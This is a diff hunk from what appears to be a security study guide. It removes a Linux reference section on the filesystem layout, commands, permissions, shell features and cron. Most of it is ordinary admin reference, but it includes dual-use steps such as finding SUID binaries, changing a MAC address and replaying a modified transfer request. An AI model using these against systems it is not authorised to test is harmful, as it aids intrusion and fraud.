 ### DevTools and Browser Security
 
@@ -3437,273 +3702,6 @@ POST /api/transfer
 {"amount": 100, "from": "checking", "to": "savings"}
 // Modify and replay
 ```
-
-#### File System Hierarchy
-```
-/                   # Root of filesystem
-├── /bin           # Essential user binaries (ls, cat, etc.)
-├── /boot          # Kernel and boot loader files
-├── /dev           # Device files (sda, tty, null)
-├── /etc           # System configuration files
-│   ├── /passwd    # User accounts (world-readable)
-│   ├── /shadow    # Password hashes (root only)
-│   ├── /group     # Group definitions
-│   ├── /gshadow   # Group passwords
-│   ├── /hosts     # Static IP mappings
-│   ├── /resolv.conf # DNS servers
-│   └── /network/interfaces # Network config
-├── /home          # User home directories
-├── /lib           # Shared libraries
-├── /mnt           # Temporary mount points
-├── /opt           # Optional/3rd party software
-├── /proc          # Process information pseudo-filesystem
-├── /root          # Root user's home
-├── /sbin          # System binaries (init, fdisk)
-├── /srv           # Service data
-├── /sys           # Sysfs kernel interface
-├── /tmp           # Temporary files (often cleared on boot)
-├── /usr           # User programs and data
-│   ├── /bin       # User commands
-│   ├── /local     # Locally installed software
-│   └── /share     # Architecture-independent data
-└── /var           # Variable data (logs, mail, cache)
-    └── /log       # System logs
-```
-
-#### Linux Commands - Complete Reference
-```bash
-# File Operations
-ls -lah                    # List all with human-readable sizes
-locate filename            # Fast DB-based file search
-whereis command           # Find binary, source, man page
-which command             # Show command path
-find / -type f -name "*.txt" 2>/dev/null   # Find files, hide errors
-grep -r "pattern" /path   # Recursive text search
-cat > file                # Interactive write mode (Ctrl+D to exit)
-cat >> file               # Interactive append mode
-touch file                # Create empty file or update timestamp
-mv source dest            # Move/rename
-rm -rf directory          # Force recursive delete
-rmdir directory           # Remove empty directory
-head -n 20 file           # First 20 lines
-tail -n 20 file           # Last 20 lines
-tail -n+200 file          # Start from line 200
-nl file                   # Number lines
-sed 's/old/new/g' file    # Replace text
-more/less file            # Paginated viewing
-
-# Network Configuration
-ifconfig eth0 192.168.1.100/24              # Set IP
-ifconfig eth0 down                          # Disable interface
-ifconfig eth0 hw ether 00:11:22:33:44:55   # Change MAC
-ifconfig eth0 up                            # Enable interface
-route add default gw 192.168.1.1           # Add gateway
-dhclient eth0                               # Request DHCP IP
-iwconfig                                    # Wireless settings
-
-# DNS Tools
-dig google.com ns         # Query nameservers
-dig @8.8.8.8 google.com  # Use specific DNS
-nslookup google.com      # Basic DNS lookup
-host google.com          # DNS lookup
-
-# Process Management
-ps aux                    # All processes with details
-top                      # Interactive process monitor
-htop                     # Better process monitor
-nice -n 10 command       # Run with lower priority
-renice -n 5 -p PID      # Change process priority
-kill -SIGHUP PID        # Send HUP signal (reload)
-kill -9 PID             # Force kill (SIGKILL)
-killall processname     # Kill by name
-jobs                    # List background jobs
-bg %1                   # Background job 1
-fg %1                   # Foreground job 1
-nohup command &         # Run immune to hangups
-
-# System Information
-uname -a                 # Kernel version
-cat /proc/version       # Detailed kernel info
-lsb_release -a          # Distribution info
-df -h                   # Disk usage human-readable
-du -sh directory        # Directory size
-free -h                 # Memory usage
-lsblk                   # Block devices tree
-lsusb                   # USB devices
-lspci                   # PCI devices
-dmesg                   # Kernel messages
-journalctl              # Systemd logs
-systemctl status        # Service status
-
-# User Management
-adduser username        # Interactive user creation
-useradd username       # Low-level user add
-passwd username        # Change password
-passwd -e username     # Force password change
-passwd -l username     # Lock account
-passwd -u username     # Unlock account
-chown user:group file  # Change ownership
-chmod 755 file         # Change permissions
-umask 022             # Default permission mask
-id                    # Current user info
-groups                # Current user's groups
-su username           # Switch user
-sudo command          # Execute as root
-visudo                # Edit sudoers safely
-vipw                  # Edit passwd safely
-vigr                  # Edit groups safely
-
-# Package Management
-apt update                      # Update package list
-apt upgrade                     # Upgrade packages
-apt dist-upgrade               # Distribution upgrade
-apt install package            # Install package
-apt remove package             # Remove package  
-apt purge package              # Remove with configs
-apt-cache search term          # Search packages
-apt-get autoremove             # Remove unused
-dpkg -i package.deb           # Install .deb file
-dpkg -l                       # List installed packages
-yum install package           # RedHat/CentOS install
-rpm -qa                       # List RPM packages
-pip install package           # Python packages
-npm install package           # Node packages
-
-# Archive & Compression
-tar -cf archive.tar files     # Create tar
-tar -xf archive.tar          # Extract tar
-tar -czf archive.tar.gz files # Create gzipped tar
-tar -xzf archive.tar.gz      # Extract gzipped tar
-gzip file                    # Compress file
-gunzip file.gz               # Decompress
-zip -r archive.zip directory # Create zip
-unzip archive.zip            # Extract zip
-dd if=input of=output bs=4M  # Bit-by-bit copy
-
-# Shell Features
-history                      # Command history
-!!                          # Previous command
-!30                         # Run command 30 from history
-sudo !!                     # Run previous as sudo
-alias ll='ls -la'           # Create alias
-unalias ll                  # Remove alias
-export VAR=value            # Set environment variable
-echo $PATH                  # Show PATH
-source ~/.bashrc            # Reload config
-eval "command"              # Execute string as command
-exec command                # Replace shell with command
-type command                # Show command type
-which command               # Show command location
-```
-
-#### Linux Special Features
-
-##### File Permissions Deep Dive
-```
-rwxrwxrwx = User|Group|Other
-421 421 421 = Permission bits
-
-r (4) = read
-w (2) = write  
-x (1) = execute
-
-Special permissions:
-SUID (4000) - Run as file owner
-SGID (2000) - Run as group owner
-Sticky (1000) - Only owner can delete
-
-chmod 4755 file    # SUID + rwxr-xr-x
-chmod u+s file     # Add SUID
-find / -perm -4000 # Find SUID files
-```
-
-##### Shell Variables & Environment
-```bash
-# Variable types
-LOCAL_VAR=value              # Local to shell
-export GLOBAL_VAR=value      # Environment variable
-readonly CONST_VAR=value     # Read-only
-
-# Important variables
-$HOME      # User home directory
-$PATH      # Command search path
-$USER      # Current username
-$SHELL     # Current shell
-$PWD       # Current directory
-$OLDPWD    # Previous directory
-$?         # Last command exit status
-$$         # Current process PID
-$!         # Last background PID
-$0         # Script/shell name
-$1-$9      # Positional parameters
-$#         # Parameter count
-$*         # All parameters as string
-$@         # All parameters as array
-
-# Shell levels
-echo $SHLVL    # Shell nesting level
-
-# Modify PATH
-PATH=$PATH:/new/directory
-export PATH
-```
-
-##### Redirection & Pipes
-```bash
-command > file      # Redirect stdout
-command 2> file     # Redirect stderr  
-command &> file     # Redirect both
-command >> file     # Append stdout
-command < file      # Input from file
-command1 | command2 # Pipe output
-2>/dev/null        # Discard errors
-&>/dev/null        # Discard all output
-```
-
-##### Cron & Scheduling
-```bash
-# Crontab format: minute hour day month weekday command
-* * * * * command           # Every minute
-0 * * * * command          # Every hour
-0 0 * * * command          # Daily at midnight
-0 0 * * 0 command          # Weekly on Sunday
-0 0 1 * * command          # Monthly on 1st
-
-# At command
-at 1:00am                  # Schedule for 1 AM
-at now + 1 hour           # In one hour
-atq                       # List scheduled
-atrm 1                    # Remove job 1
-
-# Systemd timers (modern)
-systemctl list-timers      # Show timers
-```
-
-### File Systems
-
-#### Windows File Systems
-- **FAT16**: Legacy, max 2GB partition
-- **FAT32**: Legacy, max 4GB file size
-- **NTFS**: Modern, supports permissions, encryption
-- **ReFS**: Resilient File System for servers
-- **ExFAT**: For flash drives, no 4GB limit
-
-#### Linux File Systems
-- **ext2/3/4**: Standard Linux filesystems (4 is current)
-- **XFS**: High-performance, good for large files
-- **Btrfs**: Copy-on-write with snapshots
-- **ZFS**: Advanced with built-in RAID
-- **ReiserFS**: Efficient for small files (deprecated)
-- **tmpfs**: RAM-based temporary filesystem
-
-#### Special File Types
-- **Character devices (c)**: Stream I/O (keyboards, serial)
-- **Block devices (b)**: Block I/O (hard drives)
-- **Symbolic links**: Shortcuts to files
-- **Hard links**: Multiple names for same file
-- **Named pipes (FIFO)**: Inter-process communication
-- **Sockets**: Network/IPC endpoints
-
 ---
 
 ## Networking & Infrastructure
